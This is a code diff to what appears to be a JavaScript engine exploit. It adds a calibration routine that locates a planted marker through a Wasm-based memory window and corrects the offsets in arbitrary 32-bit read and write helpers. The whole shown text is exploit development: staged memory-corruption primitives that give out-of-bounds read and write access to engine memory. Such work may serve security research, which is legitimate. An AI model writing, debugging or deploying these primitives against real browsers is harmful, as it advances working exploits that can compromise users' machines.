@@ -146,6 +146,23 @@ print('TYPEINFO_RESTORED typeInfoOk=' + (r32(ti + 0x8 - 1) === oldElem) +
 
 // Stage 4: everything below uses only Wasm get_u8/set_u8 through the window.
 const base = oB + header;
+
+// Calibrate the window against the test-only memory view: plant a marker at a
+// known address and find the index that returns it. delta is 0 if the array's
+// element addressing matches the cage offsets, non-zero otherwise.
+const calAddr = oT + header + 12345;
+memory.setUint32(calAddr, 0xcafebabe, true);
+let calIdx = -1;
+for (let i = 0; i + 1 < 0x100000; i++) {
+  if ((x.get_u8(B, i) & 0xff) === 0xbe && (x.get_u8(B, i + 1) & 0xff) === 0xba) {
+    calIdx = i;
+    break;
+  }
+}
+const delta = calIdx < 0 ? 0 : calIdx - (calAddr - base);
+print('CAL marker=' + calAddr + ' index=' + calIdx + ' delta=' + delta +
+      ' mapped=' + (calIdx >= 0));
+
 function tryRead(i) { try { return 'R' + (x.get_u8(B, i) & 0xff); } catch (e) { return 'X'; } }
 function tryWrite(i) { try { x.set_u8(B, i, 0x7e); return 'W'; } catch (e) { return 'X'; } }
 print('STAGE3 fields=[' + r32(oB) + ',' + r32(oB + 4) + ',' + r32(oB + 8) + ']');
@@ -156,7 +173,9 @@ print('STAGE3 write1000=' + tryWrite(1000) + ' readBack=' + tryRead(1000));
 function wread32(addr) {
   let v = 0;
   try {
-    for (let k = 0; k < 4; k++) v |= (x.get_u8(B, addr - base) & 0xff) << (8 * k);
+    for (let k = 0; k < 4; k++) {
+      v |= (x.get_u8(B, addr - base - delta + k) & 0xff) << (8 * k);
+    }
   } catch (e) {
     return -1;
   }
@@ -164,7 +183,9 @@ function wread32(addr) {
 }
 function wwrite32(addr, v) {
   try {
-    for (let k = 0; k < 4; k++) x.set_u8(B, (addr - base) + k, (v >>> (8 * k)) & 0xff);
+    for (let k = 0; k < 4; k++) {
+      x.set_u8(B, (addr - base - delta) + k, (v >>> (8 * k)) & 0xff);
+    }
     return true;
   } catch (e) {
     return false;
